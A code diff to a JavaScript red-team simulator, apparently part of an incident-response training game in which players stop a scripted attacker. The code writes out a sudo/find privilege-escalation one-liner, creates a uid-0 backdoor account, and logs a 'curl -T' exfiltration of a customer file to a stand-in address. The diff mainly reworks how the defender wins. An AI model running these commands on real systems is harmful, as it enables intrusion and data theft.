@@ -34,8 +34,14 @@ export class RedTeam {
     this.w = w; this.web = web; this.ip = '203.0.113.66'; this.stage = 0; this.onNarrate = onNarrate || (() => {}); this.onEnd = onEnd || (() => {});
     this.pace = pace; this.alive = true; this.ipChanges = 0; this.objective = false; this.rooted = false; this.narrated = {}; this.stall = 0;
   }
-  blockedAtNetwork() { return this.web.fw.bans.has(this.ip) || (this.web.fw.on && this.web.fw.rules.some((r) => r.from.includes(this.ip) && (r.act === 'deny' || r.act === 'reject'))); }
-  sshGuessable() { return this.web.sshConf?.passwordauthentication !== 'no' && !!this.web.users.deploy && !this.web.users.deploy.locked; }
+  blockedAtNetwork() { return !this.web.fwAllows(this.ip, this.web.svc.ssh?.port || 22); }
+  /* the attacker only ever finds the one weak password */
+  sshGuessable() { const u = this.web.users.deploy; return !!this.web.svc.ssh?.active && this.web.sshConf?.passwordauthentication !== 'no' && !!u && !u.locked && u.pass === 'dragon2025'; }
+  noWay() {
+    const u = this.web.users.deploy, why = !this.web.svc.ssh?.active ? 'SSH is stopped' : this.web.sshConf?.passwordauthentication === 'no' ? 'Password login is off' : !u ? 'The deploy account is gone' : u.locked ? 'The deploy account is locked' : 'The password they guessed no longer works';
+    return `${why}, so the attacker had no way in and gave up.`;
+  }
+  inside() { return !this.web.isolated && this.web.procs.some((p) => p.pid === this.sessionPid); }
   start() { this.loop(); this.onNarrate({ sev: 'info', text: 'Red team engaged. Watch the alerts and log search. Stop them before they reach the customer data.' }); }
   stop() { this.alive = false; }
   narrate(s, text) { if (this.narrated[s]) return; this.narrated[s] = 1; this.onNarrate({ sev: STAGES.find((x) => x.key === s)?.weight >= 3 ? 'high' : 'med', text }); }
@@ -52,12 +58,12 @@ export class RedTeam {
   }
   async tick() {
     const web = this.web, w = this.w;
-    /* if the host is isolated, the attacker loses the connection entirely */
-    if (web.isolated) { if (this.rooted) { this.narrate('iso', 'The attacker lost their connection — the host is isolated.'); } }
+    /* thrown out: the session was killed or the host cut off. Then it starts again from the outside. */
+    if (this.sessionPid && !this.inside()) return this.lost();
     /* network-level block: try to move address a couple of times, then give up */
     if (this.blockedAtNetwork() && !this.rooted) {
       if (this.ipChanges < 2) { this.ipChanges++; this.ip = `203.0.113.${rand(70, 240)}`; this.onNarrate({ sev: 'med', text: `Blocked. The attacker moved to a new address (${this.ip}) and is trying again.` }); this.stage = Math.min(this.stage, 1); return; }
-      this.alive = false; return this.onEnd({ win: true, reason: 'The attacker was blocked at the firewall and gave up. The network held.' });
+      this.alive = false; return this.onEnd({ win: true, reason: this.web.isolated ? 'web01 is cut off from the network, so the attacker gave up.' : 'The attacker was blocked at the firewall and gave up. The network held.' });
     }
     const s = STAGES[Math.min(this.stage, STAGES.length - 1)];
     switch (s.key) {
@@ -68,33 +74,41 @@ export class RedTeam {
       case 'brute': {
         for (let i = 0; i < 6; i++) web.sshAuth('deploy', { pass: 'x' + i }, this.ip);
         this.narrate('brute', s.say);
-        if (!this.sshGuessable() || this.blockedAtNetwork()) { if (++this.stall > 5) { this.alive = false; return this.onEnd({ win: true, reason: this.sshGuessable() ? 'The attacker could not get past the firewall and gave up.' : 'Password login is off, so the password guessing was useless. The attacker gave up.' }); } return; }
+        if (!this.sshGuessable() || this.blockedAtNetwork()) { if (++this.stall > 5) { this.alive = false; return this.onEnd({ win: true, reason: this.noWay() }); } return; }
         this.stall = 0; this.stage++; break;
       }
       case 'login': {
-        if (!this.sshGuessable() || this.blockedAtNetwork()) { if (++this.stall > 5) { this.alive = false; return this.onEnd({ win: true, reason: 'The attacker lost their way in and gave up.' }); } this.stage = 1; return; }
+        if (!this.sshGuessable() || this.blockedAtNetwork()) { if (++this.stall > 5) { this.alive = false; return this.onEnd({ win: true, reason: this.noWay() }); } this.stage = 1; return; }
         const a = web.sshAuth('deploy', { pass: 'dragon2025' }, this.ip);
         if (!a.ok) { this.stage = 1; return; }
         this.sessionPid = a.pid; this.rooted = false; this.narrate('login', s.say); this.stage++; break;
       }
       case 'privesc': {
-        if (!web.procs.some((p) => p.pid === this.sessionPid) || web.isolated) { this.narrate('lost', 'The attacker session was cut.'); return this.lost(); }
-        await w.run(web, 'deploy', 'sudo find /tmp -maxdepth 0 -exec whoami \\;');
+        const { out } = await w.run(web, 'deploy', 'sudo -n find /tmp -maxdepth 0 -exec whoami \\;');
+        if (!/^root$/m.test(out)) { /* the sudo rule is gone: they are in, but only as deploy */
+          if (!this.stall) this.onNarrate({ sev: 'med', text: 'They tried to become root and failed. The sudo rule they needed is gone.' });
+          if (++this.stall > 5) return this.held('The attacker got in as deploy but could not become root, and gave up.'); return;
+        }
+        this.stall = 0;
         w.log(web, 'proc', `audit: uid change 1000 -> 0 exe=/bin/bash`, { type: 'privesc', sev: 'high', user: 'deploy', ip: this.ip });
         w.emit('priv', { host: web.name, user: 'root' }); this.rooted = true; this.narrate('privesc', s.say); this.stage++; break;
       }
       case 'persist': {
-        if (web.isolated) return this.lost();
         web.addUser('support', { uid: 0 }); w.log(web, 'auth', `useradd[${rand(4000, 4999)}]: new user: name=support, uid=0`, { ip: this.ip, user: 'support', type: 'useradd', sev: 'high' });
         w.emit('user', { host: web.name, user: 'support' }); this.narrate('persist', s.say); this.stage++; break;
       }
       case 'exfil': {
-        if (web.isolated) return this.lost();
         w.log(web, 'proc', `audit: EXECVE uid=0 a0="curl" a1="-T" a2="/srv/customers.csv" dest=${this.ip}:443`, { type: 'exfil', sev: 'crit', user: 'root', ip: this.ip });
         w.emit('exfil', { host: web.name, file: '/srv/customers.csv' }); this.objective = true; this.alive = false;
         return this.onEnd({ win: false, reason: 'The attacker copied the customer card file off the host. Objective reached — they win this round.' });
       }
     }
   }
-  lost() { if (this.rooted && !this.web.procs.some((p) => p.pid === this.sessionPid)) { this.stage = Math.max(this.stage, 2); this.rooted = false; } }
+  held(reason) { this.alive = false; return this.onEnd({ win: true, reason }); }
+  lost() {
+    const back = this.narrated.persist && this.web.users.support && !this.web.users.support.locked && !this.web.isolated && !this.blockedAtNetwork();
+    this.sessionPid = null; this.stall = 0; this.rooted = false;
+    if (back) { this.sessionPid = this.web.proc('support', 'sshd: support@pts/9', { src: this.ip }).pid; this.rooted = true; this.stage = 5; this.onNarrate({ sev: 'high', text: 'You cut their session, but they came back through the hidden account "support".' }); return; }
+    this.stage = 1; this.onNarrate({ sev: 'med', text: this.web.isolated ? 'The attacker lost their connection. The host is isolated.' : 'You cut the attacker off. They will try to get back in.' });
+  }
 }
